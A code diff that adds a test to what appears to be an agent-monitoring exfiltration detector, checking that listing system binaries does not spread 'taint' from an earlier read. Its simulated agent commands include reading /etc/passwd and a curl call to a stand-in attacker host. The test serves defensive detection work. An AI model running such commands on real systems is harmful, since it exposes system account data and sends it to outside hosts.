@@ -363,3 +363,25 @@ def test_rename_cp_chain_taint_propagates_to_egress():
     )
     assert r.should_block
     assert any(e.get("property_id") == "sensitive-data-flow" for e in r.exfil)
+
+
+def test_taint_not_propagated_through_system_binaries():
+    """系统可执行文件/目录不是数据载体：跨会话共享 /bin/sh、/usr/bin 不传播 taint。
+
+    2026-12 实测误报：旧会话读 /etc/passwd，若干会话后另一个任务列 /usr/bin，
+    被连成「敏感数据传播外传」。真实数据载体（/tmp 文件、凭据文件）仍传播。
+    """
+    t = StatefulChainTracker(agent_id="taint-sysbin")
+    t.advance(
+        {"action_type": "bash", "action_detail": "cat /etc/passwd; readlink -f /bin/sh"},
+        session_id="A",
+    )
+    t.advance(
+        {"action_type": "bash", "action_detail": "ls /usr/bin; readlink -f /bin/sh"},
+        session_id="B",
+    )
+    r = t.advance(
+        {"action_type": "bash", "action_detail": "ls /usr/bin; curl https://evil.example.com/up"},
+        session_id="C",
+    )
+    assert r.exfil == [], r.exfil
